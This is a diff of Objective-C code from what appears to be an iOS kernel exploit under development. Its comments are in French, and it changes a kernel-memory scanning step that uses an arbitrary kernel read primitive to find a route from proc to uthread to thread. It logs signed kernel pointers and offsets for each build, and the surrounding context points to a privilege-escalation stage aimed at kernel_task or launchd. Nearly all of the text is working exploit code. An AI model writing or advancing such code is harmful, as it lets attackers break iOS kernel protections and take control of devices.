@@ -1660,23 +1660,25 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         @"B1 SKIP scratch test (v89: proven 5x, saves ~6 ops) scratch=%#llx",
         scratch]];
 
-    // v150: B1b -- MESURE PURE: la structure thread_ro et le chemin vers le thread.
+    // v151: B1b -- MESURE PURE: le chemin proc -> uthread -> thread.
     //
-    // Mesures v149 (runlog_v149c0..c4), sur NOTRE thread :
-    //   - thread_control_port = 0x450  (le mot vaut notre port, signe PAC)
-    //   - thread_t_tro        = 0x370  (le mot vaut l'element de la liste a
-    //                                   task+0x328)
-    //   - AUCUN mot du thread (0x00..0x640) ne vaut notre tache : sur ce build
-    //     struct thread n'a plus de champ task.
-    //   - la liste a task+0x328 a un invariant de tete valide ; ses elements sont
-    //     des thread_ro (un par thread), pas des threads.
+    // Mesure v150 (runlog_v150a), sur NOTRE thread_ro :
+    //   tro+0x00 / +0x08 = le maillon (next = prev = la tete task+0x328)
+    //   tro+0x28         = NOTRE TACHE      (thread_ro_task = 0x28, table OK)
+    //   tro+0x30         = 0xffffffdfe6db6080 (thread_ro_exc_actions = 0x30)
+    //   AUCUN champ ne vaut notre thread : le sens thread_ro -> thread
+    //   n'existe pas.  La table amont donne thread_ro_owner = 0x0, qui est ici
+    //   le maillon.
     //
-    // Le moteur duo lit *(task + task_threads) et suppose que c'est la BASE du
-    // thread.  Sur ce build c'est un thread_ro : il faut en extraire le champ
-    // owner.  C'est ce qu'on mesure ici, en dumpant les 0x60 premiers octets de
-    // NOTRE thread_ro et en cherchant le mot qui vaut notre thread.
+    // Le port probe du moteur duo a donc besoin d'un autre chemin pour obtenir
+    // la base d'un thread de SpringBoard.  Le plus court est la liste des
+    // uthread du proc : *(proc + proc_uthlist) est l'adresse du maillon uu_list
+    // du premier uthread, et le uthread est embarque dans le thread a un offset
+    // fixe.  On mesure les deux sur notre propre proc, ou le thread est connu
+    // exactement (kobject du port de controle).
     //
-    // KRW_THREAD_CHUNK=0..4 : en plus, scan du thread par tranches de 0x140.
+    // On scanne proc+0x00..0x100 et on signale toute valeur dans
+    // [thread+0x300, thread+0x900] : c'est le maillon du uthread.
     //
     // Aucune ecriture noyau.  Chaque adresse est verifiee canonique avant
     // lecture.
@@ -1692,18 +1694,17 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
     const int B1B_BUDGET = 42;
     const uint64_t kVA39 = 0x7FFFFFFFFFULL;
     const uint64_t kSign39 = 0x4000000000ULL;
-    const uint64_t kTaskEnd = 0x700;
     const uint64_t kTaskThreads = 0x328;   // MESURE v145 : liste des thread_ro
     const uint64_t kThreadTro = 0x370;     // MESURE v149 tranche 2
     const uint64_t kThreadPort = 0x450;    // MESURE v149 tranche 3
 
-    // v150 : hisse AVANT le premier goto.  Une declaration __strong (ARC) ne
+    // v151 : hisse AVANT le premier goto.  Une declaration __strong (ARC) ne
     // peut pas etre sautee par un goto -- c'est l'erreur de build de v144.
     NSString *chunkEnv = [NSProcessInfo.processInfo.environment
-        objectForKey:@"KRW_THREAD_CHUNK"];
-    long chunk = chunkEnv.length ? strtol(chunkEnv.UTF8String, NULL, 0) : -1;
-    if (chunk < -1) chunk = -1;
-    if (chunk > 4) chunk = 4;
+        objectForKey:@"KRW_PROC_CHUNK"];
+    long chunk = chunkEnv.length ? strtol(chunkEnv.UTF8String, NULL, 0) : 0;
+    if (chunk < 0) chunk = 0;
+    if (chunk > 3) chunk = 3;
 
     uint64_t (^dec39)(uint64_t) = ^uint64_t(uint64_t raw) {
         uint64_t v = raw & kVA39;
@@ -1736,7 +1737,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         uint64_t slide = info.kernelSlide;
         mach_port_t selfThreadName = mach_thread_self();
         [self writeRunLog:[NSString stringWithFormat:
-            @"B1b_SYNC v150 slide=%#llx selfpid=%d thread_name=%u chunk=%ld",
+            @"B1b_SYNC v151 slide=%#llx selfpid=%d thread_name=%u chunk=%ld",
             slide, getpid(), (unsigned)selfThreadName, chunk]];
 
         // ===== S1: notre tache -> notre espace IPC -> notre port de thread =====
@@ -1804,75 +1805,23 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         b1bOps++;
         uint64_t thread = dec39(rawKobj);
         [self writeRunLog:[NSString stringWithFormat:
-            @"S1 task=%#llx table=%#llx port=%#llx io_bits=%#x thread=%#llx ops=%d",
-            task, table, port, portBits, thread, b1bOps]];
+            @"S1 proc=%#llx task=%#llx port=%#llx io_bits=%#x thread=%#llx ops=%d",
+            p, task, port, portBits, thread, b1bOps]];
         if (!safe(thread)) {
             [self writeRunLog:@"S1 ABORT thread non canonique"];
             goto b1b_done;
         }
 
-        // ===== S2: les deux offsets deja mesures, re-verifies =====
+        // ===== S2: le maillon du uthread, cherche dans notre proc =====
+        // Toute valeur dans [thread+0x300, thread+0x900] est un candidat : le
+        // uthread est embarque dans le thread, son maillon uu_list est donc a
+        // un offset fixe au-dela de la base du thread.
         {
-            uint64_t w = 0;
-            if (safe(thread + kThreadPort) &&
-                krw_kreadbuf(thread + kThreadPort, &w, sizeof(w)) ==
-                    KRWStatusOK) {
-                b1bOps++;
-                [self writeRunLog:[NSString stringWithFormat:
-                    @"S2 thread+%#llx=%#llx dec=%#llx isSelfPort=%d ops=%d",
-                    kThreadPort, w, dec39(w), (dec39(w) == port) ? 1 : 0,
-                    b1bOps]];
-            }
-        }
-
-        // ===== S3: notre thread_ro, et son contenu =====
-        uint64_t tro = 0;
-        if (safe(thread + kThreadTro) &&
-            krw_kreadbuf(thread + kThreadTro, &tro, sizeof(tro)) ==
-                KRWStatusOK) {
-            b1bOps++;
-            tro = dec39(tro);
+            uint64_t base = p + (uint64_t)chunk * 0x100;
             [self writeRunLog:[NSString stringWithFormat:
-                @"S3 tro=%#llx (thread+%#llx) ops=%d",
-                tro, kThreadTro, b1bOps]];
-            if (safe(tro)) {
-                for (int r = 0; r < 6 && b1bOps < B1B_BUDGET - 22; r++) {
-                    uint64_t addr = tro + (uint64_t)r * 16;
-                    if (!safe(addr)) continue;
-                    uint64_t pair[2] = {0, 0};
-                    if (krw_kreadbuf(addr, pair, sizeof(pair)) != KRWStatusOK) {
-                        b1bOps++;
-                        continue;
-                    }
-                    b1bOps++;
-                    for (int k = 0; k < 2; k++) {
-                        uint64_t v = pair[k];
-                        uint64_t d = dec39(v);
-                        uint64_t off = (uint64_t)r * 16 + (uint64_t)k * 8;
-                        [self writeRunLog:[NSString stringWithFormat:
-                            @"S3_W tro+%#04llx raw=%#llx dec=%#llx canon=%d "
-                            @"isThread=%d isTask=%d isHead=%d isSelf=%d",
-                            (unsigned long long)off, v, d, safe(d) ? 1 : 0,
-                            (d == thread) ? 1 : 0, (d == task) ? 1 : 0,
-                            (d == task + kTaskThreads) ? 1 : 0,
-                            (d == tro) ? 1 : 0]];
-                    }
-                }
-            } else {
-                [self writeRunLog:@"S3 ABORT tro non canonique"];
-            }
-        } else {
-            [self writeRunLog:[NSString stringWithFormat:
-                @"S3 ABORT thread+%#llx illisible", kThreadTro]];
-        }
-
-        // ===== S4: scan du thread par tranches (optionnel) =====
-        if (chunk >= 0) {
-            uint64_t base = thread + (uint64_t)chunk * 0x140;
-            [self writeRunLog:[NSString stringWithFormat:
-                @"S4_SCAN chunk=%ld base=%#llx (thread+%#llx) ops=%d",
-                chunk, base, (uint64_t)chunk * 0x140, b1bOps]];
-            for (int r = 0; r < 20 && b1bOps < B1B_BUDGET - 2; r++) {
+                @"S2_SCAN chunk=%ld base=%#llx (proc+%#llx) ops=%d",
+                chunk, base, (uint64_t)chunk * 0x100, b1bOps]];
+            for (int r = 0; r < 16 && b1bOps < B1B_BUDGET - 2; r++) {
                 uint64_t addr = base + (uint64_t)r * 16;
                 if (!safe(addr)) continue;
                 uint64_t pair[2] = {0, 0};
@@ -1884,15 +1833,15 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                 for (int k = 0; k < 2; k++) {
                     uint64_t v = pair[k];
                     uint64_t d = dec39(v);
-                    uint64_t off = (uint64_t)chunk * 0x140 +
+                    uint64_t off = (uint64_t)chunk * 0x100 +
                                    (uint64_t)r * 16 + (uint64_t)k * 8;
+                    BOOL inThread = (d >= thread + 0x300 && d < thread + 0x900);
                     [self writeRunLog:[NSString stringWithFormat:
-                        @"S4_W thread+%#04llx raw=%#llx dec=%#llx canon=%d "
-                        @"isTask=%d isHead=%d selfPort=%d isTro=%d",
+                        @"S2_W proc+%#04llx raw=%#llx dec=%#llx canon=%d "
+                        @"isUthread=%d delta=%#llx",
                         (unsigned long long)off, v, d, safe(d) ? 1 : 0,
-                        (d == task) ? 1 : 0,
-                        (d == task + kTaskThreads) ? 1 : 0,
-                        (d == port) ? 1 : 0, (d == tro) ? 1 : 0]];
+                        inThread ? 1 : 0,
+                        (unsigned long long)(inThread ? d - thread : 0)]];
                 }
             }
         }
@@ -1902,7 +1851,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         [self writeRunLog:@"B1b_SYNC SKIP no proc/ucred or no f2b"];
     }
     [self append:[NSString stringWithFormat:
-        @"B1b v150: space=%#llx tbl=%#llx free=%d ltPort=%#llx ops=%d",
+        @"B1b v151: space=%#llx tbl=%#llx free=%d ltPort=%#llx ops=%d",
         ipcSpace, ipcTable, freeIdx, launchdPort, b1bOps]];
 
     // B2: Choose escalation target (kernel_task PID 0 preferred, launchd PID 1 fallback)
